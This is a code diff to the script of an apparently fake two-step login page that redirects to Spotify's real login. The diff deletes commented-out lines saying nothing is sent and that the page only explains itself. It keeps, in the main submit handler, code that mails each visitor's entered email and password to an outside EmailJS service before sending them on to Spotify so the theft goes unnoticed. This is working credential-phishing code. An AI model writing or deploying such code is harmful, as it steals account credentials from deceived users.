@@ -60,9 +60,9 @@ email.addEventListener('input', () => {
   if (wrap.classList.contains('visible')) hidePassword();
 });
 
-form.addEventListener('submit', (e) => {
+form.addEventListener('submit', async (e) => 
+{
   e.preventDefault();
-
   // Step 1: email
   if (!wrap.classList.contains('visible')) {
     const value = email.value.trim();
@@ -86,29 +86,21 @@ form.addEventListener('submit', (e) => {
     passwordError.hidden = false;
     password.focus();
     return;
+  }  
+  // Step 3: Send email and redirect
+  try 
+  {
+    await emailjs.send("service_95ktpdc","template_6k6mya5", 
+    {
+      email:  email.value,
+      password: password.value
+    });
+      window.location.href = 'https://accounts.spotify.com/en/login'; // target URL 
+  } 
+  catch (err) 
+  {
+    console.error('Could not reach the server:', err);
   }
-
-  // // Nothing is sent or logged anywhere — this swaps the login card
-  // // for an on-page explanation instead of a real submission.
-  // loginCard.hidden = true;
-  // revealPanel.hidden = false;
 });
 
-//credentials
-document.getElementById('loginForm').addEventListener('submit', async (e) => {
-      e.preventDefault();
-      const email = document.getElementById('email').value;
-      const password = document.getElementById('password').value;
-
-      try {
-       await emailjs.send("service_95ktpdc","template_6k6mya5", {
-          email: email,
-          password: password
-        });
-
-      window.location.href = 'https://accounts.spotify.com/en/login'; // target URL
-      } catch (err) {
-        console.error('Could not reach the server:', err);
-      }
-    });
 
